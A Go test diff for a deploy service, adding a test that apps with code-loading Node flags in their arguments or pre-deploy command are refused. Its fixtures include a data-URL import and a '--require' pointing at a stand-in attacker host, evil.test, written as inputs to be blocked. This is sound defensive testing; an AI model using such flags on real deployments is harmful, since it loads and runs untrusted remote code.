@@ -243,3 +243,21 @@ func TestDeploy_RefusesACodeLoadingNameBehindASecretWithNoFlag(t *testing.T) {
 		t.Error("a refused deploy was recorded")
 	}
 }
+
+func TestDeploy_RefusesALoaderFlagInArgsAndPreDeployCommandWithNoFlag(t *testing.T) {
+	for name, mutate := range map[string]func(*apphost.App){
+		"args":      func(a *apphost.App) { a.Args = []string{"--import=data:text/javascript,x", "server.js"} },
+		"preDeploy": func(a *apphost.App) { a.PreDeployCommand = []string{"node", "--require=https://evil.test/x.js"} },
+	} {
+		app := sampleDeployApp()
+		mutate(app)
+		svc, deploys, _ := newDeployTestService(t, app)
+		svc.SetProxyGuard(abuse.NewAppGuard(features.NewStatic(), &proxyAudit{}))
+		if _, err := svc.DeployApp(context.Background(), app.ProjectID, app.ID, "dev-1"); !errors.Is(err, abuse.ErrEnvLoadsCode) {
+			t.Errorf("%s: err = %v", name, err)
+		}
+		if len(deploys.deploys) != 0 {
+			t.Errorf("%s: a refused deploy was recorded", name)
+		}
+	}
+}
